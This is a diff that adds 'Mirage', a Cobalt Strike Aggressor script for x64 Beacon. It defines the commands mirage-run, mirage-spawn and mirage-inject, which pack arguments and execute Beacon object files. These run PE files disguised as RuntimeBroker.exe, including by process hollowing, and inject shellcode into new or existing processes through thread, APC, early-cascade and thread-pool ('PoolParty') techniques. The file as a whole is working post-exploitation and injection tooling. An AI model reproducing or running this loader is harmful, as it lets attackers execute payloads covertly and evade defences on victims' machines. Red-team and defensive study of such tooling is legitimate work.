@@ -1,0 +1,114 @@
+# Mirage — Cobalt Strike Aggressor loader for Mirage BOFs (x64 Beacon only).
+# Commands in Beacon console:
+#   mirage-run <local.exe> [skeleton.exe] [tech]
+#   mirage-spawn <local.bin> [tech] [skel.exe] [poolVariant 1-8]
+#   mirage-inject <pid> <local.bin> [tech] [poolVariant 1-8]
+# Shellcode techs: thread (default), ntcreate, apc, cascade (spawn), wth, p3, p3nt, pool
+# RunPE techs: cascade (default), apc, thread, hollow
+
+sub _field_b {
+    return bof_pack($1, "b", $2);
+}
+
+sub _field_z {
+    return bof_pack($1, "z", $2);
+}
+
+sub _run_bof {
+    local('$handle $data');
+    $handle = openf($3);
+    $data = readb($handle, -1);
+    closef($handle);
+    btask($1, $4);
+    beacon_inline_execute($1, $data, "go", $2);
+}
+
+alias mirage-run {
+    local('$bid $pePath $skel $tech $f1 $f2 $f3 $f4 $f5 $f6 $f7 $rec $key $tms $raw $h');
+    ($bid) = $1;
+    $pePath = $2;
+    $skel = iff(strlen($3) > 0, $3, "C:\\Windows\\System32\\RuntimeBroker.exe");
+    $tech = iff(strlen($4) > 0, $4, "cascade");
+
+    $h = openf($pePath);
+    if ($h == $null) { berror($bid, "mirage-run: cannot open " . $pePath); return; }
+    $raw = readb($h, -1);
+    closef($h);
+
+    # 16-byte zero XOR key: rec = key || cipher, xor with 0 keeps raw bytes unchanged
+    $key = bof_pack($bid, "iiii", 0, 0, 0, 0);
+    $rec = $key . $raw;
+    $tms = bof_pack($bid, "i", 20000);
+
+    $args = bof_pack($bid, "i", 7)
+          . _field_z($bid, $skel)
+          . _field_z($bid, "")
+          . _field_z($bid, $tech)
+          . _field_b($bid, $tms)
+          . _field_b($bid, $rec)
+          . _field_z($bid, "section")
+          . _field_z($bid, "");
+    _run_bof($bid, $args, script_resource("dist/runpe.x64.o"), "Mirage runpe (" . $tech . ")");
+}
+
+alias mirage-spawn {
+    local('$bid $bin $tech $skel $variant $h $raw $key $rec $pidb $obj $args');
+    ($bid) = $1;
+    $bin = $2;
+    $tech = iff(strlen($3) > 0, $3, "thread");
+    $skel = iff(strlen($4) > 0, $4, "");
+    $variant = iff(strlen($5) > 0, int($5), 7);
+
+    $h = openf($bin);
+    if ($h == $null) { berror($bid, "mirage-spawn: cannot open " . $bin); return; }
+    $raw = readb($h, -1);
+    closef($h);
+    $key = bof_pack($bid, "iiii", 0, 0, 0, 0);
+    $rec = $key . $raw;
+    $pidb = bof_pack($bid, "i", 0);
+
+    if ($tech eq "pool" || $tech eq "poolparty") {
+        $obj = script_resource("dist/pool_v" . $variant . ".x64.o");
+    } else {
+        $obj = script_resource("dist/inject.x64.o");
+    }
+    $args = bof_pack($bid, "i", 6)
+          . _field_z($bid, "spawn")
+          . _field_z($bid, $tech)
+          . _field_z($bid, $skel)
+          . _field_b($bid, $pidb)
+          . _field_b($bid, $rec)
+          . _field_z($bid, "");
+    _run_bof($bid, $args, $obj, "Mirage shellcode spawn (" . $tech . ")");
+}
+
+alias mirage-inject {
+    local('$bid $pid $bin $tech $variant $h $raw $key $rec $pidb $obj $args');
+    ($bid) = $1;
+    $pid = int($2);
+    $bin = $3;
+    $tech = iff(strlen($4) > 0, $4, "thread");
+    $variant = iff(strlen($5) > 0, int($5), 7);
+
+    $h = openf($bin);
+    if ($h == $null) { berror($bid, "mirage-inject: cannot open " . $bin); return; }
+    $raw = readb($h, -1);
+    closef($h);
+    $key = bof_pack($bid, "iiii", 0, 0, 0, 0);
+    $rec = $key . $raw;
+    $pidb = bof_pack($bid, "i", $pid);
+
+    if ($tech eq "pool" || $tech eq "poolparty") {
+        $obj = script_resource("dist/pool_v" . $variant . ".x64.o");
+    } else {
+        $obj = script_resource("dist/inject.x64.o");
+    }
+    $args = bof_pack($bid, "i", 6)
+          . _field_z($bid, "inject")
+          . _field_z($bid, $tech)
+          . _field_z($bid, "")
+          . _field_b($bid, $pidb)
+          . _field_b($bid, $rec)
+          . _field_z($bid, "");
+    _run_bof($bid, $args, $obj, "Mirage shellcode inject (" . $tech . ")");
+}
